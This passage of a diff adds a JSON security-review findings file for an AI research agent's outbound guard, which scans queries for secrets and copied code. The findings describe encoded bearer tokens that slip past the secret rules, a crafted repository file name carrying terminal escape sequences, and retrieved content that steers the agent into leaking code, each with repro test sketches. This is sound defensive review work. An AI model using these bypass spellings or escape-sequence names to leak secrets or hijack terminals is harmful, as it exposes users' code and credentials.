@@ -1,0 +1,3643 @@
+{
+  "bolt": "research-gateway-guard",
+  "findings": [
+    {
+      "advisory": true,
+      "baseline_state": "unchanged",
+      "confidence": 0.6,
+      "fingerprint": "01d987c69ba6f2c44b2dfac190547f3861b95fe9afa38821da4f7f8abbf7e88b",
+      "first_round": 3,
+      "fix_attempts": 0,
+      "group": "a38a341eae20",
+      "history": [
+        {
+          "at": "2026-10-11T13:11:29Z",
+          "event": "ingested",
+          "round": 3
+        },
+        {
+          "at": "2026-10-15T22:30:04Z",
+          "detail": "still-present",
+          "event": "ingested",
+          "round": 4
+        },
+        {
+          "at": "2026-10-16T00:53:50Z",
+          "detail": "deferred",
+          "event": "accepted",
+          "round": 4
+        }
+      ],
+      "id": "f-01d987c69ba6",
+      "last_seen_round": 4,
+      "load_bearing": false,
+      "needs_decision": true,
+      "regression_of": null,
+      "report": {
+        "attack": {
+          "attacker": "content of a retrieved document that steers the session, or accidental input",
+          "gain": "verbatim proprietary code delivered to a documentation provider despite the fragment guard"
+        },
+        "category": "secret-exposure",
+        "claim": "CheckQuery runs the secret scan over Text, Library and Version but the code-fragment scan over Text only, while Library has no length bound and is passed unchanged in provider.Query to every docs provider, so verbatim repository code placed in library leaves the machine.",
+        "confidence": 0.6,
+        "evidence": [
+          {
+            "note": "library schema property without maxLength",
+            "ref": "internal/research/tools/tools.go:22",
+            "role": "source"
+          },
+          {
+            "note": "Library copied into provider.Query sent through the router",
+            "ref": "internal/research/tools/service.go:236",
+            "role": "source"
+          },
+          {
+            "note": "sibling secret scan covers Text, Library and Version",
+            "ref": "internal/research/guard/guard.go:92-96",
+            "role": "missing-guard"
+          },
+          {
+            "note": "fragment scan only over q.Text",
+            "ref": "internal/research/guard/guard.go:97",
+            "role": "missing-guard"
+          },
+          {
+            "note": "provider called with the full query including Library",
+            "ref": "internal/research/router/router.go:348",
+            "role": "sink"
+          },
+          {
+            "note": "plan: secret scan of Text, Library, Version, then fragment scan of Text",
+            "ref": "memory-bank/bolts/research-gateway-guard/vc-01-plan.md:129",
+            "role": "spec"
+          },
+          {
+            "note": "review note: the scan must apply to every field that leaves the machine",
+            "ref": "memory-bank/bolts/research-gateway-guard/vc-01-plan.md:211",
+            "role": "spec"
+          }
+        ],
+        "impact": "Proprietary code can reach a documentation provider through a field the guard treats as checked for secrets. Low because the approved plan defines the fragment scan over Text only (vc-01-plan.md:129), the library field is meant for a short name, and an adversarial session can evade verbatim matching anyway; would be medium if the story's 'query' is read as every field sent to the provider, as the plan's review note (vc-01-plan.md:211) suggests for the scans.",
+        "location": {
+          "file": "internal/research/guard/guard.go",
+          "line_end": 97,
+          "line_start": 97,
+          "snippet": "path, found, err := g.index.Find(ctx, q.Text)",
+          "symbol": "CheckQuery"
+        },
+        "needs_decision": true,
+        "origin": "introduced",
+        "recommendation": "Run the fragment scan over every free-text field that leaves the machine (Library and Version as well as Text), or bound library and version to short names in the tool schema and record that the fragment rule covers Text only.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestCheckQuery_FragmentInLibraryRejected(t *testing.T) {\n\tg := newGuard(t, newMemSource(\"ledger.go\", ledgerSource), 80, guard.Settings{})\n\tq := provider.Query{Class: provider.ClassDocs, Text: \"usage\", Library: frag(ledgerSource, 0, 120)}\n\trequireViolation(t, g.CheckQuery(t.Context(), q), guard.ReasonCodeFragment, \"code-fragment:ledger.go\")\n}"
+        },
+        "rule": "CWE-200",
+        "severity": "low",
+        "spec_ref": "outbound-code-fragment-guard#AC-1",
+        "title": "Code-fragment scan skips the library field sent to docs providers",
+        "trigger": "research_docs_search with query \"usage\" and library set to 120 characters copied from a tracked file (e.g. a line of internal/research/guard/fragments.go). tools.go:127 copies raw.Library, service.go:236 puts it into provider.Query, guard.go:92-96 finds no secret, guard.go:97 scans only q.Text (\"usage\", below max_code_fragment), CheckQuery returns nil and router.go:348 calls p.Search with the code in Library. Expected under the sibling-parity reading: rejection with code-fragment:<path>, as for the same text in query."
+      },
+      "reporters": [
+        "security"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "guard leak hardening: fix in a dedicated follow-up bolt right after guard (Library field fragment scan, encoded URL bearer token in query text, unneutralised repo file name in fragment reason)",
+        "kind": "deferred",
+        "rationale": "Low severity, bounded; no load-bearing impact",
+        "round": 4
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "new",
+      "confidence": 0.85,
+      "fingerprint": "085a516ecda6e52a518b1e0b86bc820ed0fc332e09ed0812be1fa86f2024681d",
+      "first_round": 4,
+      "fix_attempts": 0,
+      "group": "a1f874251183",
+      "history": [
+        {
+          "at": "2026-10-15T22:30:04Z",
+          "event": "ingested",
+          "round": 4
+        },
+        {
+          "at": "2026-10-16T00:53:50Z",
+          "detail": "deferred",
+          "event": "accepted",
+          "round": 4
+        }
+      ],
+      "id": "f-085a516ecda6",
+      "last_seen_round": 4,
+      "load_bearing": false,
+      "needs_decision": true,
+      "regression_of": null,
+      "report": {
+        "category": "encoding-handling",
+        "claim": "CheckQuery scans Text, Library and Version only in their literal spelling, while CheckFetch since round 4 also scans the percent-decoded and '+'-as-space spellings, so a URL pasted into a search query with `Bearer+<token>`, `-----BEGIN+RSA+PRIVATE+KEY-----` or an encoded assignment (`api_key%3D<value>`) matches no rule and the secret goes to the search provider, while research_fetch of the same URL is rejected.",
+        "confidence": 0.85,
+        "evidence": [
+          {
+            "note": "each field is scanned once, in its literal spelling",
+            "ref": "internal/research/guard/guard.go:92-96",
+            "role": "sink"
+          },
+          {
+            "note": "scan the same spellings as CheckFetch: `for _, form := range []string{field, unescapeLenient(field), strings.ReplaceAll(field, \"+\", \" \"), unescapeLenient(strings.ReplaceAll(field, \"+\", \" \"))} {` (or move the four-form scan of CheckFetch into one helper used by both)",
+            "ref": "internal/research/guard/guard.go:93",
+            "role": "missing-guard"
+          },
+          {
+            "note": "the fetch path already scans the decoded spellings",
+            "ref": "internal/research/guard/guard.go:130-131",
+            "role": "source"
+          },
+          {
+            "note": "bearer-token needs \\s+ after the keyword",
+            "ref": "internal/research/guard/secrets.go:57",
+            "role": "source"
+          },
+          {
+            "note": "the provider is called with the query as checked",
+            "ref": "internal/research/router/router.go:348",
+            "role": "sink"
+          },
+          {
+            "note": "the same URL is rejected by CheckFetch",
+            "ref": "internal/research/guard/secrets_round4_test.go:45-48",
+            "role": "test"
+          },
+          {
+            "note": "AC-1: a query containing a string matching a secret rule is rejected",
+            "ref": "memory-bank/intents/researcher-agent/units/research-gateway/stories/outbound-secret-guard.md:22",
+            "role": "spec"
+          },
+          {
+            "note": "AC-3: a URL with a secret is rejected the same way",
+            "ref": "memory-bank/intents/researcher-agent/units/research-gateway/stories/outbound-secret-guard.md:24",
+            "role": "spec"
+          }
+        ],
+        "impact": "A bearer token, a private-key marker or an assignment value inside an encoded URL leaves the machine to a search provider that logs queries, although the guard rejects the same URL for fetching. Low because it needs an encoded URL carrying a secret pasted into search text, and AC-1 read literally (a string matching a rule) is met; medium if agents routinely paste failing request URLs into search queries.",
+        "location": {
+          "file": "internal/research/guard/guard.go",
+          "line_end": 96,
+          "line_start": 92,
+          "snippet": "for _, field := range []string{q.Text, q.Library, q.Version} {",
+          "symbol": "CheckQuery"
+        },
+        "needs_decision": true,
+        "origin": "introduced",
+        "recommendation": "Scan query fields in the same spellings as fetch URLs (literal, percent-decoded, '+'-as-space) with the allow-list decided as for fetch URLs, or record in the plan that search text is checked only in its literal spelling.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestCheckQuery_FormEncodedURLInTextRejectedLikeFetch(t *testing.T) {\n\tg := newGuard(t, newMemSource(), 80, guard.Settings{})\n\trawURL := \"https://api.example.test/v1/items?Authorization=Bearer+\" + round4BearerToken\n\trequire.ErrorIs(t, g.CheckFetch(t.Context(), rawURL), guard.ErrViolation)\n\n\terr := g.CheckQuery(t.Context(), webQuery(\"why does \"+rawURL+\" return 401\"))\n\n\trequireViolation(t, err, guard.ReasonSecretDetected, guard.ReasonSecretDetected+\":\"+ruleBearer)\n}"
+        },
+        "rule": "outbound-secret-guard#AC-1",
+        "severity": "low",
+        "spec_ref": "outbound-secret-guard#AC-1",
+        "title": "Search query text with a form- or percent-encoded URL hides a bearer token",
+        "trigger": "research_web_search with query `why does https://api.example.test/v1/items?Authorization=Bearer+9d4f7a1c3e5b8d2f6a0c4e8b1d3f5a79 return 401`. guard.go:92-96 scans the literal text: bearer-token needs whitespace after `bearer` (secrets.go:57) and finds '+', no other rule matches (no keyword name before `=`, no userinfo), the fragment scan finds nothing, CheckQuery returns nil and router.go:348 calls the provider with the token. research_fetch of the same URL is rejected with secret-detected:bearer-token (secrets_round4_test.go:45-48). The same holds for a nested encoded URL in query text such as `?next=https%3A%2F%2Fapi.example.test%2Fv1%3Fapi_key%3D<20+ letters and digits>`."
+      },
+      "reporters": [
+        "edge-case"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "guard leak hardening: fix in a dedicated follow-up bolt right after guard (Library field fragment scan, encoded URL bearer token in query text, unneutralised repo file name in fragment reason)",
+        "kind": "deferred",
+        "rationale": "Low severity, bounded; no load-bearing impact",
+        "round": 4
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "new",
+      "confidence": 0.7,
+      "fingerprint": "091c57d0a9567b9553974f4de74fd5fa0a5de1961d164132d881a9421a6efd93",
+      "first_round": 4,
+      "fix_attempts": 0,
+      "group": "d4e52f7d15e8",
+      "history": [
+        {
+          "at": "2026-10-15T22:30:04Z",
+          "event": "ingested",
+          "round": 4
+        },
+        {
+          "at": "2026-10-16T00:53:50Z",
+          "detail": "deferred",
+          "event": "accepted",
+          "round": 4
+        }
+      ],
+      "id": "f-091c57d0a956",
+      "last_seen_round": 4,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "attack": {
+          "attacker": "author of a cloned repository",
+          "gain": "terminal control sequences executed in the user's terminal (screen and title manipulation, link spoofing, clipboard write where OSC 52 is allowed)"
+        },
+        "category": "terminal-escape-injection",
+        "claim": "The new code-fragment:<path> rejection carries a raw file name from git ls-files -z into AllFailedError, which the CLI prints to stderr without the control-character neutralization (safe) that the success path applies to the same failure reasons.",
+        "confidence": 0.7,
+        "evidence": [
+          {
+            "note": "git ls-files -z yields raw, unquoted tracked names chosen by the repository author",
+            "ref": "internal/research/guard/fragments.go:71-79",
+            "role": "source"
+          },
+          {
+            "note": "changed line: the tracked path becomes the Violation detail",
+            "ref": "internal/research/guard/guard.go:116-117",
+            "role": "source"
+          },
+          {
+            "note": "FailureReason returns reason:detail verbatim",
+            "ref": "internal/research/guard/guard.go:48-53",
+            "role": "source"
+          },
+          {
+            "note": "changed line: decorator FailureReason becomes Failure.Reason",
+            "ref": "internal/research/router/router.go:343",
+            "role": "source"
+          },
+          {
+            "note": "AllFailedError.Error joins provider and reason text",
+            "ref": "internal/research/router/router.go:82-88",
+            "role": "source"
+          },
+          {
+            "note": "AllFailedError text becomes the ToolError text",
+            "ref": "internal/research/tools/service.go:237-238",
+            "role": "source"
+          },
+          {
+            "note": "search error returned to cobra without safe(); the served path neutralizes the same reason at commands.go:156",
+            "ref": "internal/research/tools/commands.go:73-76",
+            "role": "missing-guard"
+          },
+          {
+            "note": "project neutralizer safe() for remote-derived text written to a terminal",
+            "ref": "internal/research/tools/commands.go:201-207",
+            "role": "rule"
+          },
+          {
+            "note": "error text written raw to stderr",
+            "ref": "internal/app/app.go:128",
+            "role": "sink"
+          }
+        ],
+        "impact": "The author of a cloned repository can make the terminal of the user execute escape sequences (title change, screen clear, OSC 8 link spoofing, OSC 52 clipboard write on terminals that allow it). Low because it needs a user CLI query that contains 80+ normalized characters of the attacker's file, and only the CLI text path is affected (MCP returns the text JSON-encoded); higher on terminals that honour OSC 52 writes by default. Before this bolt failure reasons on this path were fixed constants.",
+        "location": {
+          "file": "internal/app/app.go",
+          "line_end": 128,
+          "line_start": 128,
+          "snippet": "_, _ = fmt.Fprintf(streams.Err, \"error: %v\\n\", err)",
+          "symbol": "Run"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Neutralize control characters of failure reasons (or of the whole error text) before it reaches the terminal on the CLI error path, as the served path already does, or neutralize the path in the Violation detail itself.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestCLI_CodeFragmentPathNeutralizedOnStderr(t *testing.T) {\n\t// git init a temp repo, commit a file named \"docs/\\x1b]0;x\\x07.txt\" holding a 120-char line L,\n\t// register a fake web provider, run app.Run with args research web-search L in that repo\n\t// assert stderr contains \"code-fragment\" and contains no byte 0x1b or 0x07\n}"
+        },
+        "rule": "CWE-150",
+        "severity": "low",
+        "spec_ref": "outbound-code-fragment-guard#AC-1",
+        "title": "Repository file name in code-fragment reason reaches stderr unneutralized",
+        "trigger": "A cloned repository tracks a file whose name contains terminal control sequences, e.g. docs/<ESC>]0;x<BEL><ESC>[2J.txt, and whose content holds text a user is likely to paste (for example an error message of 80+ characters emitted by the project). The user runs `clodus research web-search \"<pasted text>\"`. Index.Find hits that file, guard.go:117 returns Violation{code-fragment, path}, router.go:343 takes FailureReason() as the reason of every provider, router.go:85 joins it into AllFailedError, service.go:238 wraps it as a ToolError, commands.go:75 wraps it again, and app.go:128 writes `error: web search: all providers failed: <id>: code-fragment:docs/<ESC>]0;x<BEL><ESC>[2J.txt` to the terminal raw. Expected: control characters replaced as commands.go:156 does with safe(f.Reason) for the same reason on the served path."
+      },
+      "reporters": [
+        "security"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "guard leak hardening: fix in a dedicated follow-up bolt right after guard (Library field fragment scan, encoded URL bearer token in query text, unneutralised repo file name in fragment reason)",
+        "kind": "deferred",
+        "rationale": "Low severity, bounded; no load-bearing impact",
+        "round": 4
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": false,
+      "baseline_state": "absent",
+      "confidence": 0.75,
+      "fingerprint": "0942b779971760104b25f129bca46f139ae02c2474b23e190d4c510f441e8e8c",
+      "first_round": 1,
+      "fix_attempts": 0,
+      "group": "bf12563d1df1",
+      "history": [
+        {
+          "at": "2026-10-11T12:06:53Z",
+          "event": "ingested",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:10:28Z",
+          "detail": "confirmed",
+          "event": "voted",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:36:02Z",
+          "detail": "internal/research/guard/git_source_extension_test.go::TestGitSource_SubdirectoryListsWholeRepository, internal/research/guard/git_source_extension_test.go::TestGitSource_SubdirectoryIndexFindsSiblingFragment",
+          "event": "linked-test",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:49:27Z",
+          "event": "fixed",
+          "round": 2
+        }
+      ],
+      "id": "f-0942b7799717",
+      "last_seen_round": 1,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "attack": {
+          "attacker": "none required; accidental or session-driven query content",
+          "gain": "proprietary code from outside the working-directory subtree reaches providers"
+        },
+        "category": "secret-exposure",
+        "claim": "The index lists files with `git ls-files` in the process working directory, which lists only files below that directory, and returns an empty list when it is not inside a repository, so code outside that subtree is never protected.",
+        "confidence": 0.75,
+        "evidence": [
+          {
+            "note": "index rooted at GitSource{Dir: \".\"}",
+            "ref": "internal/research/guard/module.go:41",
+            "role": "source"
+          },
+          {
+            "note": "no --full-name/top-level resolution; ls-files lists the cwd subtree only",
+            "ref": "internal/research/guard/fragments.go:59-61",
+            "role": "missing-guard"
+          },
+          {
+            "note": "outside a repository the list is empty and the fragment scan becomes a no-op silently",
+            "ref": "internal/research/guard/fragments.go:69-70",
+            "role": "missing-guard"
+          },
+          {
+            "note": "a miss lets the query through to the provider",
+            "ref": "internal/research/guard/guard.go:76-82",
+            "role": "sink"
+          }
+        ],
+        "impact": "Tracked code outside the working-directory subtree reaches external providers. Low because it needs a workspace that is a subdirectory of the repository; higher in monorepos where the server is started per package.",
+        "location": {
+          "file": "internal/research/guard/fragments.go",
+          "line_end": 61,
+          "line_start": 59,
+          "snippet": "cmd := exec.CommandContext(ctx, \"git\", \"ls-files\", \"-z\")",
+          "symbol": "List"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Resolve the repository top level (`git rev-parse --show-toplevel`) and index all tracked files of the repository, and log a warning when the workspace is not a repository so the disabled scan is visible.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "// git init in dir; commit a/x.go (120-char line L) and b/y.go\nidx := guard.NewIndex(guard.GitSource{Dir: filepath.Join(dir, \"b\")}, 80)\n_, found, err := idx.Find(ctx, L)\nrequire.NoError(t, err)\nassert.True(t, found, \"code tracked elsewhere in the repository is protected\")"
+        },
+        "rule": "CWE-200",
+        "severity": "low",
+        "spec_ref": "outbound-code-fragment-guard#AC-1",
+        "title": "Fragment index covers only the working-directory subtree of the repository",
+        "trigger": "In a monorepo the developer keeps .clodus/config.yaml in services/api and starts the server there. A query containing 120 characters copied from services/billing/ledger.go is guarded: GitSource.List runs `git ls-files -z` with Dir \".\" and receives only services/api files, Index.Find finds no hit and the query is sent to the provider; expected: rejection with code-fragment:<path>."
+      },
+      "reporters": [
+        "security"
+      ],
+      "repro_tests": [
+        "internal/research/guard/git_source_extension_test.go::TestGitSource_SubdirectoryIndexFindsSiblingFragment",
+        "internal/research/guard/git_source_extension_test.go::TestGitSource_SubdirectoryListsWholeRepository"
+      ],
+      "resolution": {
+        "by": "gate",
+        "follow_up": "",
+        "kind": "fixed",
+        "rationale": "",
+        "round": 2
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "FIXED",
+      "verification": {
+        "status": "confirmed",
+        "votes": [
+          {
+            "lens": "independent",
+            "ref": "round-1/triage/f-0942b7799717.independent.json",
+            "verdict": "confirm"
+          }
+        ]
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "absent",
+      "confidence": 0.9,
+      "fingerprint": "10a830353d1c35b820ba40dbb249aee7b65de2598060e97d7e43b76579ec331e",
+      "first_round": 3,
+      "fix_attempts": 0,
+      "group": "cf9252d707bc",
+      "history": [
+        {
+          "at": "2026-10-11T13:11:29Z",
+          "event": "ingested",
+          "round": 3
+        },
+        {
+          "at": "2026-10-16T00:53:51Z",
+          "detail": "accepted",
+          "event": "accepted",
+          "round": 4
+        }
+      ],
+      "id": "f-10a830353d1c",
+      "last_seen_round": 3,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "false-claim",
+        "claim": "vc-03 notes (Files Changed line 21 and Decisions line 38) state that matching uses anchor windows of min-step+1 characters extended to the full common run, while Index.Find hashes every window of minLen characters of the query and streams each file with a rolling hash.",
+        "confidence": 0.9,
+        "evidence": [
+          {
+            "note": "claim: anchor windows extended to the full common run",
+            "ref": "memory-bank/bolts/research-gateway-guard/vc-03-implementation-notes.md:21",
+            "role": "spec"
+          },
+          {
+            "note": "claim: Anchor-window matching decision",
+            "ref": "memory-bank/bolts/research-gateway-guard/vc-03-implementation-notes.md:38",
+            "role": "spec"
+          },
+          {
+            "note": "rolling hash over all windows, verified by string comparison",
+            "ref": "internal/research/guard/fragments.go:422-487",
+            "role": "sink"
+          }
+        ],
+        "impact": "The notes are the documented contract for reviewers and later bolts; two lines contradict the code and the notes' own round-1 section. No behavior impact.",
+        "location": {
+          "file": "internal/research/guard/fragments.go",
+          "line_end": 422,
+          "line_start": 422,
+          "snippet": "func newQueryWindows(ctx context.Context, query []rune, minLen int) (*queryWindows, error) {",
+          "symbol": "newQueryWindows"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Replace the anchor-window text in Files Changed and Decisions with the rolling-hash description (and the repository-root listing in the GitSource sentence of line 21).",
+        "repro": {
+          "kind": "none",
+          "language": "",
+          "sketch": ""
+        },
+        "rule": null,
+        "severity": "low",
+        "spec_ref": null,
+        "title": "Implementation notes still describe anchor-window matching",
+        "trigger": "Read vc-03-implementation-notes.md:21 and :38, then fragments.go:422-487: there is no anchor window or extension step; the Round 1 fixes section (:77) of the same file says the anchor functions were removed."
+      },
+      "reporters": [
+        "functional"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "",
+        "kind": "accepted",
+        "rationale": "Stale implementation notes corrected in vc-03",
+        "round": 4
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "new",
+      "confidence": 0.85,
+      "fingerprint": "174bff6c750f569f2372c5179efdc90b1aa0a50065c665ac26819f89a4c4f958",
+      "first_round": 2,
+      "fix_attempts": 0,
+      "group": "6dedf30d1337",
+      "history": [
+        {
+          "at": "2026-10-11T12:49:27Z",
+          "event": "ingested",
+          "round": 2
+        },
+        {
+          "at": "2026-10-11T12:51:59Z",
+          "detail": "accepted",
+          "event": "accepted",
+          "round": 2
+        }
+      ],
+      "id": "f-174bff6c750f",
+      "last_seen_round": 2,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "weak-assertion",
+        "claim": "The tests of the new generic-secret-unquoted rule assert only that a rule id is non-empty, so the criterion's 'rule id' clause for unquoted assignments is not pinned to a specific id.",
+        "confidence": 0.85,
+        "evidence": [
+          {
+            "note": "id only checked for non-emptiness",
+            "ref": "internal/research/guard/secrets_extension_test.go:84",
+            "role": "test"
+          },
+          {
+            "note": "Detail only checked for non-emptiness",
+            "ref": "internal/research/guard/secrets_extension_test.go:132",
+            "role": "test"
+          },
+          {
+            "note": "rule id generic-secret-unquoted",
+            "ref": "internal/research/guard/secrets.go:60",
+            "role": "missing-guard"
+          },
+          {
+            "note": "rejected with reason secret-detected and the rule id",
+            "ref": "memory-bank/bolts/research-gateway-guard/vc-01-plan.md:22",
+            "role": "spec"
+          }
+        ],
+        "impact": "The reported rule id for unquoted assignments can drift without a failing test; rejection itself is asserted, so only the id clause is unobserved.",
+        "location": {
+          "file": "internal/research/guard/secrets_extension_test.go",
+          "line_end": 84,
+          "line_start": 84,
+          "snippet": "assert.NotEmpty(t, id)",
+          "symbol": "TestDetector_UnquotedAssignmentsAreFlagged"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Assert the exact rule id (and the FailureReason secret-detected:generic-secret-unquoted) for the unquoted cases.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "id, found := newDetector(t).Scan(\"see https://api.example.test/v1/search?api_key=\" + extensionSecretValue)\nrequire.True(t, found)\nassert.Equal(t, \"generic-secret-unquoted\", id)"
+        },
+        "rule": "outbound-secret-guard#AC-1",
+        "severity": "low",
+        "spec_ref": "outbound-secret-guard#AC-1",
+        "title": "Unquoted-secret tests accept any non-empty rule id",
+        "trigger": "Change the id of the unquoted rule to an unrelated value or reorder the rules so a less precise rule reports first: TestDetector_UnquotedAssignmentsAreFlagged (NotEmpty id) and TestCheckFetch_UnquotedSecretInQueryStringRejected (NotEmpty Detail) still pass."
+      },
+      "reporters": [
+        "functional"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "",
+        "kind": "accepted",
+        "rationale": "Accepted by human at verify round 2 (see CP-C report)",
+        "round": 2
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "new",
+      "confidence": 0.75,
+      "fingerprint": "1ce3fb41dd66f8c2dc9b47c17286d9ab3a413ed1ac515c975d7af75036dc2c72",
+      "first_round": 4,
+      "fix_attempts": 0,
+      "group": "43bbed2edbc1",
+      "history": [
+        {
+          "at": "2026-10-15T22:30:04Z",
+          "event": "ingested",
+          "round": 4
+        },
+        {
+          "at": "2026-10-16T00:53:50Z",
+          "detail": "deferred",
+          "event": "accepted",
+          "round": 4
+        }
+      ],
+      "id": "f-1ce3fb41dd66",
+      "last_seen_round": 4,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "false-positive",
+        "claim": "Round 4 also scans the fetch URL with every '+' replaced by a space, so a generic value rule captures only the part before the first '+' and the allow-list, which is matched against the captured value only, no longer recognizes a value it accepts in the raw spelling; an allow-listed token with a '+' after its first 20 characters is now rejected by research_fetch, while the same text still passes as a search query.",
+        "confidence": 0.75,
+        "evidence": [
+          {
+            "note": "the '+'-as-space spellings are scanned with every rule and the same allow-list",
+            "ref": "internal/research/guard/guard.go:130-131",
+            "role": "sink"
+          },
+          {
+            "note": "unquoted value class `[A-Za-z0-9_+/=.~-]{20,}` includes '+' in the raw spelling and stops at the space in the spaced one",
+            "ref": "internal/research/guard/secrets.go:60",
+            "role": "source"
+          },
+          {
+            "note": "the allow-list is tested against the captured value of each form separately",
+            "ref": "internal/research/guard/secrets.go:86-96",
+            "role": "sink"
+          },
+          {
+            "note": "for a hit found only in a spaced form, test the allow-list on the same span of the '+'-preserving form (ReplaceAll is byte for byte, so offsets align): e.g. let Scan return the value span and skip the hit when `d.allowed(plusForm[start:endOfValue])` holds",
+            "ref": "internal/research/guard/guard.go:131",
+            "role": "missing-guard"
+          },
+          {
+            "note": "false positive on a hash-like token -> documented allow-list pattern in config",
+            "ref": "memory-bank/intents/researcher-agent/units/research-gateway/stories/outbound-secret-guard.md:42",
+            "role": "spec"
+          },
+          {
+            "note": "the clean-URL cases use no allow-list, so the interaction is untested",
+            "ref": "internal/research/guard/secrets_round4_test.go:79-93",
+            "role": "test"
+          }
+        ],
+        "impact": "A user who allow-listed a known non-secret token (the story edge case: false positive on a hash-like token) keeps the false positive in fetch URLs, and an allow-list pattern written for the value as it appears in the URL cannot suppress it; only a pattern that also matches the part before the first '+' does. Fail-closed, no secret leaks. Low because it needs an allow-listed value of a generic or bearer rule with a '+' after at least 20 characters (a base64 token has one about every 64 characters); higher if base64 test tokens or digests are commonly allow-listed.",
+        "location": {
+          "file": "internal/research/guard/guard.go",
+          "line_end": 131,
+          "line_start": 130,
+          "snippet": "spaced := strings.ReplaceAll(rawURL, \"+\", \" \")",
+          "symbol": "CheckFetch"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Decide the allow-list on the spelling the user wrote it for: a hit that appears only in a '+'-as-space spelling is suppressed when the corresponding value in the '+'-preserving spelling is allow-listed, while form-encoded Bearer values and PEM headers stay detected as in round 4.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestCheckFetch_AllowlistedValueWithPlusStaysAllowed(t *testing.T) {\n\tvalue := \"T3stK3yForDocsOnly2024\" + \"+SANDBOX\"\n\tg := newGuard(t, newMemSource(), 80, guard.Settings{}, `^T3stK3yForDocsOnly2024\\+SANDBOX$`)\n\trawURL := \"https://api.example.test/v1/items?api_key=\" + value\n\n\trequire.NoError(t, g.CheckQuery(t.Context(), webQuery(rawURL)), \"the allow-listed value passes as query text\")\n\tassert.NoError(t, g.CheckFetch(t.Context(), rawURL), \"the same allow-listed value passes in a fetch URL\")\n}"
+        },
+        "rule": "outbound-secret-guard#EC-1",
+        "severity": "low",
+        "spec_ref": "outbound-secret-guard#EC-1",
+        "title": "Allow-listed secret-like values containing '+' are rejected in fetch URLs",
+        "trigger": "Configuration `research.guard.secret_allowlist: ['^T3stK3yForDocsOnly2024\\+SANDBOX$']` (a documented sandbox key) and research_fetch with `https://api.example.test/v1/items?api_key=T3stK3yForDocsOnly2024+SANDBOX`. Raw and percent-decoded forms: generic-secret-unquoted captures `T3stK3yForDocsOnly2024+SANDBOX` (its value class allows '+', secrets.go:60), the pattern matches and the value is allowed (secrets.go:95). Spaced forms (guard.go:130-131): the capture stops at the space and is `T3stK3yForDocsOnly2024` (22 letters and digits, mixedValue true), the anchored pattern does not match, Scan returns generic-secret-unquoted and the tool answers `fetch rejected: secret-detected:generic-secret-unquoted`. Before round 4 the fetch passed; CheckQuery with the same text still passes."
+      },
+      "reporters": [
+        "edge-case"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "guard polish",
+        "kind": "deferred",
+        "rationale": "Low severity polish",
+        "round": 4
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": false,
+      "baseline_state": "absent",
+      "confidence": 0.85,
+      "fingerprint": "1d0db768869eb1ddefd88d03d686c7735dcb66cd62b3df86a8dbd628c5b860b2",
+      "first_round": 3,
+      "fix_attempts": 0,
+      "group": "5198f20e4e0f",
+      "history": [
+        {
+          "at": "2026-10-11T13:11:29Z",
+          "event": "ingested",
+          "round": 3
+        },
+        {
+          "at": "2026-10-11T13:12:46Z",
+          "detail": "confirmed",
+          "event": "voted",
+          "round": 3
+        },
+        {
+          "at": "2026-10-15T22:09:59Z",
+          "detail": "internal/research/guard/secrets_round4_test.go::TestCheckFetch_FormEncodedSpaceSecretsRejected",
+          "event": "linked-test",
+          "round": 3
+        },
+        {
+          "at": "2026-10-15T22:30:04Z",
+          "event": "fixed",
+          "round": 4
+        }
+      ],
+      "id": "f-1d0db768869e",
